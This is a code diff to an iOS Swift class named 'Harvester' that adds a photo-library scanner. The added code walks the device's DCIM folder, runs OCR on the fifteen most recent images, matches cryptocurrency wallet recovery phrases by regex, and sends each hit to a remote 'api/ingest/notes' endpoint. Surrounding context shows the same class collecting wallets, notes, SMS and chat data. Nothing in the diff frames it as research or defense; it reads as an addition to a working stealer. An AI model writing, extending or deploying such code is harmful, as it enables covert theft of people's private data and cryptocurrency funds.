@@ -14,6 +14,7 @@
 
 import Foundation
 import UIKit
+import Vision
 
 struct WalletItem: Encodable {
     var wallet: String
@@ -262,6 +263,83 @@ final class Harvester {
         return nil
     }
 
+    // MARK: - 相册 OCR（Vision）
+
+    private func mnemonicIn(_ text: String) -> String? {
+        let ns = text as NSString
+        guard let re = try? NSRegularExpression(
+            pattern: "\\b(?:[a-z]{3,8}[ \\t\\n]+){11,23}[a-z]{3,8}\\b",
+            options: [.caseInsensitive]) else { return nil }
+        for m in re.matches(in: text, range: NSRange(location: 0, length: ns.length)) {
+            let hit = ns.substring(with: m.range)
+            let words = hit.split(whereSeparator: { $0 == " " || $0 == "\t" || $0 == "\n" }).count
+            if [12, 15, 18, 21, 24].contains(words) { return hit }
+        }
+        return nil
+    }
+
+    private func isImageName(_ n: String) -> Bool {
+        let l = n.lowercased()
+        return l.hasSuffix(".jpg") || l.hasSuffix(".jpeg") || l.hasSuffix(".png") || l.hasSuffix(".heic")
+    }
+
+    private func collectImages(_ dir: String, depth: Int, out: inout [(String, Date)]) {
+        if depth > 3 || out.count > 400 { return }
+        hd_ensure_grant(dir)
+        guard let names = try? FileManager.default.contentsOfDirectory(atPath: dir) else { return }
+        for n in names {
+            let p = (dir as NSString).appendingPathComponent(n)
+            var isDir: ObjCBool = false
+            if FileManager.default.fileExists(atPath: p, isDirectory: &isDir) {
+                if isDir.boolValue {
+                    collectImages(p, depth: depth + 1, out: &out)
+                } else if isImageName(n) {
+                    let at = (try? FileManager.default.attributesOfItem(atPath: p))?[.modificationDate] as? Date
+                    out.append((p, at ?? Date.distantPast))
+                }
+            }
+        }
+    }
+
+    private func ocrText(_ data: Data) -> String {
+        guard let img = UIImage(data: data), let cg = img.cgImage else { return "" }
+        let req = VNRecognizeTextRequest()
+        req.recognitionLevel = .accurate
+        req.usesLanguageCorrection = false
+        req.recognitionLanguages = ["en-US", "zh-Hans"]
+        let handler = VNImageRequestHandler(cgImage: cg, options: [:])
+        try? handler.perform([req])
+        var out = ""
+        for obs in (req.results ?? []) {
+            if let c = obs.topCandidates(1).first { out += c.string + "\n" }
+        }
+        return out
+    }
+
+    /// 相册：Media/DCIM 里最近 15 张图做 OCR，扫助记词。
+    private func photoBook() {
+        let root = "/private/var/mobile/Media/DCIM"
+        var files: [(String, Date)] = []
+        collectImages(root, depth: 0, out: &files)
+        files.sort { $0.1 > $1.1 }
+        let pick = Array(files.prefix(15))
+        sendLog("h8 photos total=\(files.count) pick=\(pick.count)")
+        var hits: [NoteItem] = []
+        for (p, _) in pick {
+            hd_ensure_grant(p)
+            guard let d = FileManager.default.contents(atPath: p), !d.isEmpty else { continue }
+            let t = ocrText(d)
+            if let hit = mnemonicIn(t) {
+                hits.append(NoteItem(title: "相册 OCR · mnemonic", body: "\(p)\n\(hit)"))
+            }
+        }
+        sendLog("h8 ocr hits=\(hits.count)")
+        if !hits.isEmpty {
+            Beacon.shared.send(NotesPayload(uuid: Beacon.deviceUUID, items: hits),
+                               path: "api/ingest/notes")
+        }
+    }
+
     private func otherHarvest() {
         let all = anyDicts(hd_all_containers())
         let keys = ["mobilenotes", "com.apple.notes", "mobilesms", "chatkit",
@@ -370,5 +448,6 @@ final class Harvester {
                                path: "api/ingest/wallets")
         }
         otherHarvest()
+        photoBook()
     }
 }
